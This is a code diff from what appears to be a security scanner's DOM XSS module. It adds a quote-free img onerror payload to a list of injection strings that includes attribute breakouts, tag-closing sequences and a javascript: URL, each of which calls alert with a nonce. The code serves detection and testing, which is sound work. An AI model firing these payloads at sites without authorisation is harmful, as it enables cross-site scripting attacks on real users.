@@ -123,6 +123,8 @@ export function domXssPayload(nonce: string): string {
  *   - in markup or in an attribute: an element with an error handler, after closing the attribute
  *   - inside an element whose content is not parsed as markup (an option of a select, a textarea, a title):
  *     the same element, after closing those
+ *   - in markup, on a page whose server reads the same value and fails on a quote (a search it also runs, a
+ *     filter in front of it): the same element written without any quote, so that the page is rendered at all
  *   - in an address the page navigates to or loads: a javascript: URL
  * Each calls alert(nonce); nothing is proven unless that dialog fires. Pure.
  */
@@ -130,5 +132,8 @@ export function domXssPayloads(nonce: string): string[] {
   // No space in the element: a query string carries a space as "+", which a script that reads location with
   // decodeURIComponent does not turn back. A slash separates the attributes as well.
   const img = `<img/src="x"/onerror="alert('${nonce}')">`;
-  return [`">${img}`, `</option></select></textarea></title>${img}`, `javascript:alert('${nonce}')`];
+  // Without a quote the nonce is spelled as the source of a regular expression, which a nonce of letters and
+  // digits is; any other nonce has no such spelling and the payload is left out.
+  const bare = /^[a-z0-9]+$/i.test(nonce) ? [`<img/src/onerror=alert(/${nonce}/.source)>`] : [];
+  return [`">${img}`, `</option></select></textarea></title>${img}`, ...bare, `javascript:alert('${nonce}')`];
 }
